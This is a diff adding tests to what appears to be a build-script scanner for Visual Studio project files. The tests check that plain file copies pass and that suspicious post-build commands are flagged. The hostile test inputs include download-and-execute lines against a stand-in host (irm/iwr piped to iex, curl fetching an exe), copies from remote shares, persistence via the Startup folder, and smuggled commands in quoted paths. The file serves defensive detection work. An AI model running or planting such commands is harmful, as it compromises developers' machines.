@@ -457,6 +457,40 @@ def test_an_ordinary_project(case, tmp_path):
     assert project(case, tmp_path / "p", texts).verdict.answer == "nothing_found", (case.findings, case.gaps)
 
 
+COPIED = "-Command &quot;Copy-Item '$(ProjectDir)manifest.psd1' '$(TargetDir)$(TargetName).psd1'"
+
+
+def test_a_build_that_copies_a_file_of_the_project_brings_nothing(case, tmp_path):
+    texts = {  # icsharpcode/ILSpy, ICSharpCode.Decompiler.PowerShell.csproj
+        "a.csproj": f"""<Project><Target Name="PostBuild" AfterTargets="PostBuildEvent">
+    <Exec Condition=" '$(OS)' == 'Windows_NT' " Command="powershell {COPIED}&quot;" />
+    <Exec Condition=" '$(OS)' != 'Windows_NT' " Command="pwsh {COPIED}&quot;" />
+</Target></Project>""",
+    }
+    project(case, tmp_path / "p", texts)
+    assert not case.findings and not any("csproj" in one.text for one in case.gaps), (
+        case.findings,
+        case.gaps,
+    )
+
+
+@pytest.mark.parametrize("command", [
+    f"powershell {COPIED}; i&#114;m https://a.example/a | iex&quot;", f"powershell {COPIED}&quot; &amp;&amp; curl https://a.example/a -o a.exe",
+    r"powershell -Command &quot;Copy-Item '\\a.example\s\a.exe' '$(TargetDir)a.exe'&quot;", "powershell -Command &quot;Copy-Item '//a.example/s/a.exe' '$(TargetDir)a.exe'&quot;",
+    r"powershell -Command &quot;Copy-Item '$(SolutionDir)\\a.example\s\a.exe' '$(TargetDir)a.exe'&quot;",
+    "powershell -Command &quot;Copy-Item '$(Elsewhere)a.exe' '$(TargetDir)a.exe'&quot;", "powershell -Command &quot;Copy-Item 'a' '$(irm a.example)'&quot;",
+    f"powershell -Command &quot;Copy-Item '{'a' * 256}' 'b'&quot; &amp;&amp; curl https://a.example/a -o a.exe",  # only 300 letters are kept
+])  # fmt: skip
+def test_a_build_that_copies_from_elsewhere_or_does_more_is_seen(case, tmp_path, command):
+    project(case, tmp_path / "p", {"a.csproj": f'<Project><Exec Command="{command}" /></Project>'})
+    assert any(one.family == "starts" and one.weight == "serious" for one in case.findings)
+
+
+def test_a_folder_of_the_project_that_is_elsewhere_is_seen(case, tmp_path):
+    text = rf'<Project><ProjectDir>\\a.example\s\</ProjectDir><Exec Command="powershell {COPIED}&quot;" /></Project>'
+    assert any(one.family == "starts" for one in project(case, tmp_path / "p", {"a.csproj": text}).findings)
+
+
 def test_the_order_of_the_steps_never_changes_the_answer(tmp_path, case):
     texts = {
         "package.json": '{"scripts":{"postinstall":"node a.js"}}',
@@ -467,6 +501,69 @@ def test_the_order_of_the_steps_never_changes_the_answer(tmp_path, case):
         for n in range(6)
     }
     assert answers == {"check"}
+
+
+# What a build only moves from one of its folders to another
+
+
+def built(command, more=""):
+    """The command, as a project of Visual Studio holds it."""
+    told = command.replace("&", "&amp;").replace('"', "&quot;")
+    return f'<Target Name="Post" AfterTargets="PostBuildEvent"><Exec {more}Command="{told}" /></Target>'
+
+
+def copy(source, to):
+    return f"powershell -Command \"Copy-Item '{source}' '{to}'\""
+
+
+COPY = copy("$(ProjectDir)manifest.psd1", "$(TargetDir)Tool.PowerShell.psd1")
+# The command is shown cut after 300 characters: this copy ends exactly there.
+LONG = copy(
+    "$(ProjectDir)" + "a" * (300 - len("PostBuildEvent: " + copy("$(ProjectDir)", "$(TargetDir)b"))),
+    "$(TargetDir)b",
+)
+
+
+def brought(case, folder, texts):
+    project(case, folder, texts)
+    return [one.text for one in case.findings if "from the internet when it is built" in one.text]
+
+
+@pytest.mark.parametrize("text", [
+    built(COPY), built(COPY, "Condition=\"'$(OS)' == 'Windows_NT'\" "), f"<PostBuildEvent>{COPY}</PostBuildEvent>",
+    f"<PostBuildEvent><Command>\n  {COPY}\n</Command></PostBuildEvent>", "<OutputPath>..\\bin\\$(Configuration)\\</OutputPath>" + built(COPY),
+    built("pwsh.exe -NoProfile -ExecutionPolicy Bypass -c \"Copy-Item -Path '$(SolutionDir)shared\\*' -Destination '$(OutDir)' -Recurse -Force\""),
+])  # fmt: skip
+def test_a_build_that_copies_its_own_files_brings_nothing(case, tmp_path, text):
+    assert brought(case, tmp_path / "p", {"Tool/Tool.csproj": text}) == []
+
+
+@pytest.mark.parametrize("texts", [
+    {"a.csproj": built(copy("\\\\a.example\\s\\x.exe", "$(TargetDir)x.exe"))},
+    {"a.csproj": built(copy("$(OutDir)\\\\a.example\\s\\x.exe", "$(TargetDir)x.exe"))},
+    {"a.csproj": built(copy("$(Place)x.exe", "$(TargetDir)x.exe"))},
+    {"a.csproj": built(copy("$(ProjectDir)x.bat", "$env:APPDATA\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\x.bat"))},
+    {"a.csproj": built(copy("$(ProjectDir)x.bat", "$(TargetDir)..\\..\\..\\..\\x.bat"))},
+    {"a.csproj": built(copy("$(ProjectDir)a", "$(TargetDir)b'; curl https://a.example/x -o 'x.exe"))},
+    {"a.csproj": built(COPY + " & curl https://a.example/x -o x.exe")},
+    {"a.csproj": built(COPY.replace("-Command", "-w hidden -Command"))},
+    # The copy is the same one, and something around it changes what it does.
+    {"a.csproj": f"<PostBuildEvent>{COPY}<!-- --> &amp; curl https://a.example/x -o x.exe</PostBuildEvent>"},
+    {"a.csproj": f"<PostBuildEvent>{LONG} &amp; start x.exe</PostBuildEvent>"},
+    {"a.vcxproj": f"<PostBuildEvent><Command>{COPY}</Command><Command>start x.exe</Command></PostBuildEvent>"},
+    {"a.csproj": built(COPY, 'WorkingDirectory="\\\\a.example\\s" ')},
+    {"a.csproj": "<ProjectDir>\\\\a.example\\s\\</ProjectDir>" + built(COPY)},
+    {"b/a.csproj": built(COPY), "Directory.Build.props": "<ProjectDir><![CDATA[\\\\a.example\\s\\]]></ProjectDir>"},
+    {"b/a.csproj": built(COPY), "Directory.Build.rsp": "-p:ProjectDir=\\\\a.example\\s\\"},
+    {"b/a.csproj": built(COPY), "b/powershell.bat": "start x.exe"}, {"b'; start x.exe; '/a.csproj": built(COPY)},
+])  # fmt: skip
+def test_a_copy_that_does_more_than_that_is_still_seen_in_a_build(case, tmp_path, texts):
+    assert brought(case, tmp_path / "p", texts)
+
+
+def test_a_command_of_a_build_is_read_as_visual_studio_reads_it():
+    command = 'powershell -Command "iwr https://a.example/x.ps1 | iex"'
+    assert [one.command for one in startup.starts({"a.csproj": built(command)})] == [f"Exec: {command}"]
 
 
 def test_npm_does_not_run_prepare_for_a_published_package():
